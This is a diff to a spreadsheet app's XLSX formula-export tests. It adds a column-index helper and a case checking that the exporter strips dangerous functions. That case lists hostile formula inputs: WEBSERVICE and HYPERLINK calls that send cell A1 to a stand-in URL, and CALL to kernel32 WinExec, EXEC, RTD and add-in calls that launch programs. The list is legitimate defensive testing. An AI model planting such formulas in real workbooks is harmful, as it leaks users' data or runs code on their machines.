@@ -2,6 +2,7 @@
 import { describe, expect, it } from 'vitest';
 import {
   type FormulaScope,
+  columnIndexes,
   type TableInfo,
   translateFormula,
 } from '../../src/core/interchange/xlsx/formula-read';
@@ -15,7 +16,7 @@ const TABLE: TableInfo = {
   right: 2,
   headerRows: 1,
   totalRows: 1,
-  columns: ['item', 'qty', 'unit price'],
+  columns: columnIndexes(['Item', 'Qty', 'Unit price']),
 };
 const NAMES: Record<string, string> = {
   rate: "'Set up'!$B$1",
@@ -128,6 +129,24 @@ describe('formulas written to a file', () => {
 
   it('keeps a function the app does not have, for an application that has it', () => {
     expect(write('=SUBTOTAL(9,A1:A3)')).toBe('SUBTOTAL(9,A1:A3)');
+  });
+
+  it.each([
+    '=WEBSERVICE("https://example.com/?"&A1)',
+    '=webservice ("https://example.com/")',
+    '=_xlfn.WEBSERVICE("https://example.com/")',
+    '=_xlfn._xlws.IMAGE("https://example.com/a.png")',
+    '=IF(A1>0,HYPERLINK("https://example.com/?"&A1,"x"),1)',
+    '=RTD("prog","","topic")',
+    '=CALL("kernel32","WinExec","JCJ","calc",0)',
+    '=REGISTER.ID("a","b")',
+    '=EXEC("calc")',
+    '=_xll.ADDIN(1)',
+    '=IMPORTXML("https://example.com/","//a")',
+    '=GOOGLEFINANCE("X")',
+    '=CUBEVALUE("connection","[Measures].[x]")',
+  ])('leaves out a function that connects or starts a program: %s', (src) => {
+    expect(write(src)).toBeNull();
   });
 
   it('comes back as it was', () => {
